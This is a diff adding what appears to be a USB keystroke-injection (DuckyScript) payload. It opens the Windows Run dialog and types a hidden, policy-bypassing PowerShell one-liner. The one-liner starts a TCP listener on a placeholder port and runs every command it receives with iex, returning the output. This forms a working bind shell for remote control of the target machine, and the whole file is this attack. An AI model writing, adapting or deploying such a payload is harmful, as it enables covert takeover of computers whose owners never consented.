@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$l=New-Object
+STRING  Net.Sockets.TcpListener([Net.IPAddress]::Any,#PORT#);$l.Start();$c=$l.AcceptTcpClient();$s=$c.
+STRING GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,65535))
+STRING  -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$o=(iex $d 2>&1|Out-String)+'PS>
+STRING  ';$ob=([Text.Encoding]::ASCII).GetBytes($o);$s.Write($ob,0,$ob.Length);$s.Flush()}"
+ENTER
